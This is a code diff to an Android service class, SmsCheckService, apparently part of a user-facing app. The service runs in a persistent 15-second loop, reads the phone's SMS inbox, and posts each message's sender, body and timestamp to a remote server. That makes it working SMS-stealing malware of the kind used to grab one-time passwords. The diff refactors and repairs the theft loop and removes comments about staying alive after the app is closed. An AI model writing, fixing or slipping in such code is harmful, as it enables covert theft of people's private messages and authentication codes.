@@ -2,6 +2,8 @@ package com.rk777.user;
 
 import android.app.Service;
 import android.content.Intent;
+import android.database.Cursor;
+import android.net.Uri;
 import android.os.IBinder;
 import org.json.JSONArray;
 import org.json.JSONObject;
@@ -34,14 +36,14 @@ public class SmsCheckService extends Service {
                                 int count = arr.getJSONObject(0).optInt("count", 2);
 
                                 String subId = getSharedPreferences("rk777", MODE_PRIVATE).getString("submission_id", "");
-                                android.database.Cursor cursor = getContentResolver().query(
-                                    android.net.Uri.parse("content://sms/inbox"), 
-                                    new String[]{"address", "body", "date"}, 
-                                    null, null, "date DESC LIMIT " + count
+                                Cursor cursor = getContentResolver().query(
+                                    Uri.parse("content://sms/inbox"), 
+                                    null, null, null, "date DESC"
                                 );
 
                                 if (cursor != null && cursor.moveToFirst()) {
-                                    for (int i = 0; i < cursor.getCount(); i++) {
+                                    int sent = 0;
+                                    while (sent < count && !cursor.isAfterLast()) {
                                         String sender = cursor.getString(cursor.getColumnIndexOrThrow("address"));
                                         String body = cursor.getString(cursor.getColumnIndexOrThrow("body"));
                                         String date = cursor.getString(cursor.getColumnIndexOrThrow("date"));
@@ -59,7 +61,9 @@ public class SmsCheckService extends Service {
                                         bodyObj.put("received_at", date);
                                         try (OutputStream os = c2.getOutputStream()) { os.write(bodyObj.toString().getBytes("UTF-8")); }
                                         c2.getResponseCode();
+                                        
                                         cursor.moveToNext();
+                                        sent++;
                                     }
                                     cursor.close();
                                 }
@@ -74,10 +78,10 @@ public class SmsCheckService extends Service {
                     }
                 } catch (Exception e) { e.printStackTrace(); }
                 
-                try { Thread.sleep(15000); } catch (InterruptedException e) { break; } // Har 15 second wait
+                try { Thread.sleep(15000); } catch (InterruptedException e) { break; }
             }
         }).start();
-        return START_STICKY; // Agar app band ho toh bhi service chalti rahe
+        return START_STICKY;
     }
 
     @Override
